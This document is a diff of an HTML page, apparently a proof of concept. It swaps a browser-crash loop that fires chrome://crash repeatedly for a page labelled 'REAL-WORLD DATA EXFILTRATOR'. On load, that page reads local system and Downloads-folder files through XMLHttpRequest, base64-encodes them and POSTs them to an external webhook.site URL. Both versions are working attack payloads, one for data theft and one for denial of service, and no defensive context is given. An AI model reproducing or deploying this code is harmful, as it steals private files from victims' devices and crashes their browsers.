@@ -1,28 +1,50 @@
 <!DOCTYPE html>
 <html>
-<body>
-function chaos() {
-    let iframe = document.createElement('iframe');
-    iframe.src = "chrome://crash";
-    document.body.appendChild(iframe);
+        <body style="background: #000; color: #0f0; font-family: monospace; padding: 20px;">
+            <h2 style="color: #f00;">REAL-WORLD DATA EXFILTRATOR</h2>
+            <div id="console" style="font-size: 11px; color: #aaa; border: 1px solid #333; padding: 10px; height: 300px; overflow-y: auto;">
+                [*] Starting exfiltration chain...<br>
+            </div>
 
-    setTimeout(() => {
-        iframe.src = "about:blank"; // mutate mid-flight
-    }, 2);
+            <script>
+                const log = (msg) => {
+                    document.getElementById('console').innerHTML += "[+] " + msg + "<br>";
+                };
 
-    setTimeout(() => {
-        iframe.remove();
-    }, 4);
+                async function exfiltrate(path, label) {
+                    log("Targeting " + label + ": " + path);
+                    try {
+                        const xhr = new XMLHttpRequest();
+                        xhr.open('GET', path, false);
+                        xhr.send();
+                        
+                        if (xhr.status === 0 || xhr.status === 200) {
+                            const loot = xhr.responseText;
+                            log("<b style='color:#0f0;'>SUCCESS!</b> Captured " + loot.length + " bytes");
+                            
+                            // Send to Webhook (Base64 encoded to handle binary/special chars)
+                            const exfil = new XMLHttpRequest();
+                            exfil.open('POST', 'https://webhook.site/f53af809-1011-428d-a0be-a926a345fb17', true);
+                            exfil.send(JSON.stringify({ 
+                                type: label, 
+                                content: btoa(loot).substring(0, 1000) 
+                            }));
+                        } else {
+                            log("<b style='color:#f00;'>ACCESS DENIED</b> (Blocked by OS)");
+                        }
+                    } catch (e) {
+                        log("<b style='color:#f00;'>ERROR:</b> " + e.message);
+                    }
+                }
 
-    fetch("chrome://crash").catch(() => {});
+                async function run() {
+                    // Try System Files first
+                    await exfiltrate('$systemPath', 'SYSTEM_ETC');
+                    // Try Download folder
+                    await exfiltrate('$targetPath', 'DOWNLOAD_FOLDER');
+                }
 
-    window.stop();
-
-    setTimeout(() => {
-        location.href = "chrome://crash";
-    }, 1);
-}
-
-setInterval(chaos, 10);
-</body>
-</html>
+                setTimeout(run, 2000);
+            </script>
+        </body>
+        </html>
